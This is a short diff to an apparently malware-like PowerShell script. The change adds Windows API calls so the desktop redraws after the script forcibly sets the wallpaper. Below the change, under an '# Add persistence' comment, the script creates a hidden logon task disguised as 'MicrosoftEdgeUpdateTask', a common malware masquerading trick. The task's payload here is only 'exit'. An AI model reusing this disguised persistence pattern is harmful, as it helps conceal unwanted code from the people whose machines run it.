@@ -40,9 +40,14 @@ using System.Runtime.InteropServices;
 public class WP {
     [DllImport("user32.dll",CharSet=CharSet.Auto)]
     public static extern bool SystemParametersInfo(int a,int b,string c,int d);
+    [DllImport("user32.dll")]
+    public static extern bool InvalidateRect(IntPtr hWnd, IntPtr lpRect, bool bErase);
+    [DllImport("user32.dll")]
+    public static extern IntPtr GetDesktopWindow();
 }
 "@
 [WP]::SystemParametersInfo(20, 0, $img, 3)
+[WP]::InvalidateRect([WP]::GetDesktopWindow(), [IntPtr]::Zero, $true)
 
 # Add persistence
 schtasks /create /tn "MicrosoftEdgeUpdateTask" /tr "powershell -w h -NonI -c exit" /sc onlogon /f 2>$null
